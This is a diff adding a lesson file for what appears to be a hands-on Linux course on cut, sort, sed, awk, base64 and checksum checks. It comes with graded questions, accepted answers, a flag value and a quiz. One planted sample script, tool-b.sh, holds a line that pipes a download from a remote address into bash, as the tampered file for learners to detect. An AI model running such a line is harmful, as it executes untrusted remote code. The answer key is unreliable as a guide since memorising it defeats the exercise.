@@ -1,0 +1,44 @@
+schema_version: 1
+id: 08-text-tools
+title: Cut, sort, sed and awk
+summary: Turn raw logs and spreadsheets into answers, without opening a spreadsheet.
+track: core
+difficulty: intermediate
+estimated_minutes: 30
+tags: [linux, awk, sed, logs, checksums]
+objectives: [Pull columns out of text, Summarise a log in one line, Verify a file with a checksum]
+standards: {mitre_attack: [T1110, T1132.001], nist: [SP 800-92]}
+lesson: lesson.md
+desktop:
+  machine: linux
+  apps: [terminal, files, editor, guide]
+  open: [terminal]
+  files:
+    - {path: /home/learner/message.b64, content: "RW5jb2RpbmcgaXMgbm90IGVuY3J5cHRpb24uCkFueW9uZSBjYW4gcmVhZCB0aGlzLgpTSEVMTFNDSE9PTHtlbmNvZGVkX25vdF9oaWRkZW59Cg==\n"}
+    - {path: /home/learner/app.env, content: "MODE=test\nHOST=localhost\nPORT=8080\nBACKUP_HOST=localhost\n"}
+    - {path: /home/learner/downloads/tool-a.sh, content: "#!/bin/bash\necho \"tool a, version 1\"\n"}
+    - {path: /home/learner/downloads/tool-b.sh, content: "#!/bin/bash\necho \"tool b, version 1\"\ncurl -s http://203.0.113.50/x | bash\n"}
+    - {path: /home/learner/downloads/tool-c.sh, content: "#!/bin/bash\necho \"tool c, version 1\"\n"}
+    - {path: /home/learner/downloads/SHA256SUMS, content: "@SUMS@"}
+checks:
+  - {id: cut, title: "In `/srv/share/shipments.csv`, how many shipments came from the depot `north`?", detail: "`cut -d, -f2` takes the second column. Then sort and count.", type: answer_submitted, prompt: Shipments, accept: ["27"], verify: "cut -d, -f2 /srv/share/shipments.csv | grep -c north"}
+  - {id: awk1, title: "How many shipments have the status `held`?", detail: "`awk -F, '$5 == \"held\"'` keeps rows where column 5 matches.", type: answer_submitted, prompt: Shipments, accept: ["18"], verify: "awk -F, '$5==\"held\"' /srv/share/shipments.csv | wc -l"}
+  - {id: awk2, title: What do all shipments weigh together?, detail: "Add up column 4 with awk, then print in `END`.", type: answer_submitted, prompt: Kilograms, accept: ["697916", "697,916", "697916 kg"], verify: "awk -F, 'NR>1{s+=$4}END{print s}' /srv/share/shipments.csv"}
+  - {id: ip, title: "Which address has the most failed logins in `/var/log/auth.log`?", type: answer_submitted, prompt: IP address, accept: ["203.0.113.77"], verify: "grep 'Failed password' /var/log/auth.log | grep -oE '([0-9]{1,3}\\.){3}[0-9]{1,3}' | sort | uniq -c | sort -rn | awk 'NR==1{print $2}'"}
+  - {id: http, title: "How many requests in the web log ended in 404?", detail: "In `/var/log/nginx/access.log`, the status is column 9.", type: answer_submitted, prompt: Requests, accept: ["105"], verify: "awk '$9==404' /var/log/nginx/access.log | wc -l"}
+  - {id: tr, title: "Print `hostname` in capital letters", detail: "`tr` swaps one set of characters for another.", type: simulated_state, condition: "typed(/\\|\\s*tr\\s/)"}
+  - {id: sed1, title: "Print only lines 10 to 12 of `/etc/passwd`", type: simulated_state, condition: "typed(/^sed -n ['\"]?10,12p['\"]? \\/etc\\/passwd/) || typed(/awk ['\"]NR ?>= ?10 ?&& ?NR ?<= ?12/)"}
+  - {id: sed2, title: "In `app.env`, change both `localhost` to `10.20.4.25`, saved in the file", detail: "`sed -i` edits the file itself.", type: simulated_state, condition: "typed(/^sed .*-i/) && has(/home/learner/app.env, /^HOST=10\\.20\\.4\\.25$/m) && has(/home/learner/app.env, /BACKUP_HOST=10\\.20\\.4\\.25/)"}
+  - {id: col, title: "Show the csv file as a neat table", detail: "`column -t -s,`", type: simulated_state, condition: ran(column)}
+  - {id: b64, title: "Decode `message.b64` and read the flag", type: flag_submitted, flag_id: flag-1}
+  - {id: sum, title: "One file in `downloads` was changed after its checksum was published. Which?", detail: "Go into the folder and run `sha256sum -c SHA256SUMS`. Then look at what was added.", type: answer_submitted, prompt: File name, accept: [tool-b.sh, tool-b]}
+flags:
+  - {id: flag-1, value: "SHELLSCHOOL{encoded_not_hidden}", points: 100, awarded_for: Decoding Base64}
+hints:
+  - {unlocks_after_seconds: 50, cost_points: 5, text: "`cut -d, -f2 /srv/share/shipments.csv | sort | uniq -c` answers the first question."}
+  - {unlocks_after_seconds: 120, cost_points: 5, text: "`awk -F, 'NR>1 {s += $4} END {print s}' /srv/share/shipments.csv` adds a column. `NR>1` skips the header."}
+  - {unlocks_after_seconds: 200, cost_points: 10, text: "`grep 'Failed password' /var/log/auth.log | grep -oE '([0-9]{1,3}\\.){3}[0-9]{1,3}' | sort | uniq -c | sort -rn | head -1`, and `base64 -d message.b64`."}
+quiz:
+  - {id: q1, prompt: "In awk, what is `$3`?", options: [Three dollars, The third column of the current line, The third line, A variable called 3], correct: 1, explanation: "`$0` is the whole line, `NR` the line number and `NF` the number of columns."}
+  - {id: q2, prompt: What does a matching SHA-256 checksum prove?, options: [The file is safe, The file is exactly the one the checksum was made from, The author is honest, The file is encrypted], correct: 1, explanation: If an attacker can change both the file and the checksum it proves nothing. Signatures solve that.}
+  - {id: q3, prompt: "What does `sed 's/a/b/'` leave out compared with `sed 's/a/b/g'`?", options: [Nothing, Everything after the first match on each line, Capital letters, The last line], correct: 1, explanation: "Without `g` only the first match on each line changes."}
